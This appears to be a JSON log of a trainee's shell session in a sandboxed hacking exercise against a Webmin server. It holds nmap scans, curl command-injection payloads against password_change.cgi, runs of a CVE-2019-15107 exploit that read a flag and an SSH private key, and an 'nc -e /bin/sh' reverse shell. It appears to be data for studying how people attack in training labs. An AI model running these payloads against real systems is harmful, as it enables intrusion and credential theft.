@@ -1,0 +1,911 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-85-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594798160.366278,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ls",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cat ssh2john.py",
+   "t_start": 7.530625104904175,
+   "t_enter": 7.530625104904175,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "clear",
+   "t_start": 39.12775707244873,
+   "t_enter": 39.12775707244873,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ls",
+   "t_start": 40.30539917945862,
+   "t_enter": 40.30539917945862,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap",
+   "t_start": 44.86188197135925,
+   "t_enter": 44.86188197135925,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ifconfig",
+   "t_start": 47.877711057662964,
+   "t_enter": 47.877711057662964,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap 192.168.128.0",
+   "t_start": 84.32733917236328,
+   "t_enter": 84.32733917236328,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap 192.168.128.0/24",
+   "t_start": 131.1308171749115,
+   "t_enter": 131.1308171749115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ifconfig",
+   "t_start": 219.6130609512329,
+   "t_enter": 219.6130609512329,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nmap 10.1.135.0/24",
+   "t_start": 232.0031180381775,
+   "t_enter": 232.0031180381775,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap 10.1.135.0/",
+   "t_start": 301.98126316070557,
+   "t_enter": 301.98126316070557,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap 10.1.135.0/16",
+   "t_start": 305.8672671318054,
+   "t_enter": 305.8672671318054,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ping 172.18.1.5",
+   "t_start": 434.87198400497437,
+   "t_enter": 434.87198400497437,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap 172.18.1.5",
+   "t_start": 446.37382102012634,
+   "t_enter": 446.37382102012634,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 792.2794570922852,
+   "t_enter": 792.2794570922852,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ls&old=foo&new1=bar&new2=bar' -H\"Referer: http://172.18.1.5:10000\"",
+   "t_start": 1669.4738399982452,
+   "t_enter": 1669.4738399982452,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar' -H\"Referer: http://172.18.1.5:10000\"",
+   "t_start": 2016.6766901016235,
+   "t_enter": 2016.6766901016235,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "git clone https://github.com/jas502n/CVE-2019-15107",
+   "t_start": 2051.343960046768,
+   "t_enter": 2051.343960046768,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ls",
+   "t_start": 2055.788283109665,
+   "t_enter": 2055.788283109665,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "cd CVE-2019-15107/",
+   "t_start": 2060.050747156143,
+   "t_enter": 2060.050747156143,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ls",
+   "t_start": 2062.530869960785,
+   "t_enter": 2062.530869960785,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "python CVE_2019_15107.py",
+   "t_start": 2070.4956619739532,
+   "t_enter": 2070.4956619739532,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cat README.md",
+   "t_start": 2081.6713931560516,
+   "t_enter": 2081.6713931560516,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000",
+   "t_start": 2207.7096869945526,
+   "t_enter": 2207.7096869945526,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 id",
+   "t_start": 2226.053833961487,
+   "t_enter": 2226.053833961487,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls",
+   "t_start": 2316.6580340862274,
+   "t_enter": 2316.6580340862274,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 pwd",
+   "t_start": 2344.3727371692657,
+   "t_enter": 2344.3727371692657,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "ls /root",
+   "t_start": 2355.249305009842,
+   "t_enter": 2355.249305009842,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root",
+   "t_start": 2365.4681730270386,
+   "t_enter": 2365.4681730270386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root/",
+   "t_start": 2380.379307985306,
+   "t_enter": 2380.379307985306,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root/; pwd",
+   "t_start": 2386.688733100891,
+   "t_enter": 2386.688733100891,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/; pwd",
+   "t_start": 2399.9032020568848,
+   "t_enter": 2399.9032020568848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/; ls",
+   "t_start": 2404.6451029777527,
+   "t_enter": 2404.6451029777527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/; ls",
+   "t_start": 2411.66326212883,
+   "t_enter": 2411.66326212883,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/; ls -al",
+   "t_start": 2425.5441801548004,
+   "t_enter": 2425.5441801548004,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root/;",
+   "t_start": 2441.3408501148224,
+   "t_enter": 2441.3408501148224,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root/ pwd;",
+   "t_start": 2469.957149028778,
+   "t_enter": 2469.957149028778,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls -al /root/;",
+   "t_start": 2482.370385169983,
+   "t_enter": 2482.370385169983,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'cd /root; ls';",
+   "t_start": 2547.533113002777,
+   "t_enter": 2547.533113002777,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'cd /root; ls -al';",
+   "t_start": 2552.160057067871,
+   "t_enter": 2552.160057067871,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'cd /root; pwd';",
+   "t_start": 2558.0479221343994,
+   "t_enter": 2558.0479221343994,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'ls';",
+   "t_start": 2569.834954023361,
+   "t_enter": 2569.834954023361,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'pwd';",
+   "t_start": 2573.6464550495148,
+   "t_enter": 2573.6464550495148,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 bash -c 'pwd'",
+   "t_start": 2577.411556005478,
+   "t_enter": 2577.411556005478,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 /bin/bash -c 'echo anal'",
+   "t_start": 2625.4949181079865,
+   "t_enter": 2625.4949181079865,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 pwd",
+   "t_start": 2634.981698989868,
+   "t_enter": 2634.981698989868,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root",
+   "t_start": 2647.139023065567,
+   "t_enter": 2647.139023065567,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/ & ls",
+   "t_start": 2713.1454751491547,
+   "t_enter": 2713.1454751491547,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/",
+   "t_start": 2725.9130029678345,
+   "t_enter": 2725.9130029678345,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/ & echo hello",
+   "t_start": 2745.187217950821,
+   "t_enter": 2745.187217950821,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root/ & echo hello'",
+   "t_start": 2773.193072080612,
+   "t_enter": 2773.193072080612,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root/ && echo hello'",
+   "t_start": 2782.9912390708923,
+   "t_enter": 2782.9912390708923,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root/ && pwd'",
+   "t_start": 2807.91592502594,
+   "t_enter": 2807.91592502594,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/ && pwd",
+   "t_start": 2818.7122461795807,
+   "t_enter": 2818.7122461795807,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cat /root/flag",
+   "t_start": 2861.415901184082,
+   "t_enter": 2861.415901184082,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 pwd",
+   "t_start": 2871.489035129547,
+   "t_enter": 2871.489035129547,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cd /root/",
+   "t_start": 2885.4287781715393,
+   "t_enter": 2885.4287781715393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 pwd",
+   "t_start": 2903.037754058838,
+   "t_enter": 2903.037754058838,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 touch file",
+   "t_start": 2913.056020975113,
+   "t_enter": 2913.056020975113,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls /root/ > file",
+   "t_start": 2927.6051111221313,
+   "t_enter": 2927.6051111221313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 cat file",
+   "t_start": 2935.352130174637,
+   "t_enter": 2935.352130174637,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 ls",
+   "t_start": 2950.5726330280304,
+   "t_enter": 2950.5726330280304,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "ls",
+   "t_start": 2985.9594230651855,
+   "t_enter": 2985.9594230651855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 pwd",
+   "t_start": 3011.234869003296,
+   "t_enter": 3011.234869003296,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /root'",
+   "t_start": 3030.283553123474,
+   "t_enter": 3030.283553123474,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /root/WARNING-READ-ME.txt'",
+   "t_start": 3047.5796179771423,
+   "t_enter": 3047.5796179771423,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'find *.txt'",
+   "t_start": 3254.1165959835052,
+   "t_enter": 3254.1165959835052,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root/ && pwd'",
+   "t_start": 3309.5937371253967,
+   "t_enter": 3309.5937371253967,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root/; pwd'",
+   "t_start": 3314.3636310100555,
+   "t_enter": 3314.3636310100555,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /root; pwd'",
+   "t_start": 3319.157811164856,
+   "t_enter": 3319.157811164856,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /'",
+   "t_start": 3341.0837931632996,
+   "t_enter": 3341.0837931632996,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home'",
+   "t_start": 3351.2355761528015,
+   "t_enter": 3351.2355761528015,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/alive'",
+   "t_start": 3360.630063056946,
+   "t_enter": 3360.630063056946,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/alice'",
+   "t_start": 3367.5243141651154,
+   "t_enter": 3367.5243141651154,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/bob'",
+   "t_start": 3374.744835138321,
+   "t_enter": 3374.744835138321,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/eve'",
+   "t_start": 3379.759770154953,
+   "t_enter": 3379.759770154953,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/eve/.ssh'",
+   "t_start": 3404.021008014679,
+   "t_enter": 3404.021008014679,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh/id_rsa'",
+   "t_start": 3422.1508510112762,
+   "t_enter": 3422.1508510112762,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/eve/.ssh'",
+   "t_start": 3451.837963104248,
+   "t_enter": 3451.837963104248,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh/id_rsa.pub'",
+   "t_start": 3458.796765089035,
+   "t_enter": 3458.796765089035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "ls",
+   "t_start": 3482.313835144043,
+   "t_enter": 3482.313835144043,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home'",
+   "t_start": 3503.6810009479523,
+   "t_enter": 3503.6810009479523,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/debian'",
+   "t_start": 3510.8046741485596,
+   "t_enter": 3510.8046741485596,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/debian'",
+   "t_start": 3521.1654040813446,
+   "t_enter": 3521.1654040813446,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/debian/.ansible'",
+   "t_start": 3532.5831110477448,
+   "t_enter": 3532.5831110477448,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home/debian/.ansible/tmp'",
+   "t_start": 3538.474040031433,
+   "t_enter": 3538.474040031433,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /'",
+   "t_start": 3568.6588730812073,
+   "t_enter": 3568.6588730812073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /root'",
+   "t_start": 3581.8677611351013,
+   "t_enter": 3581.8677611351013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'find -L / *.txt'",
+   "t_start": 3659.964775085449,
+   "t_enter": 3659.964775085449,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'find -L / -name \"*.txt\"'",
+   "t_start": 3681.805660009384,
+   "t_enter": 3681.805660009384,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "ls",
+   "t_start": 3941.752820968628,
+   "t_enter": 3941.752820968628,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /root'",
+   "t_start": 3954.1033091545105,
+   "t_enter": 3954.1033091545105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /'",
+   "t_start": 3960.837058067322,
+   "t_enter": 3960.837058067322,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -al /home'",
+   "t_start": 3971.648022174835,
+   "t_enter": 3971.648022174835,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home'",
+   "t_start": 4066.4276039600372,
+   "t_enter": 4066.4276039600372,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home'",
+   "t_start": 4072.3652679920197,
+   "t_enter": 4072.3652679920197,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "ping 172.18.1.5",
+   "t_start": 4083.0711920261383,
+   "t_enter": 4083.0711920261383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'pwd'",
+   "t_start": 4093.712371110916,
+   "t_enter": 4093.712371110916,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "nc -l 8080",
+   "t_start": 4281.197868108749,
+   "t_enter": 4281.197868108749,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'nc -e /bin/sh 10.1.135.83 8080'",
+   "t_start": 4345.606297016144,
+   "t_enter": 4345.606297016144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
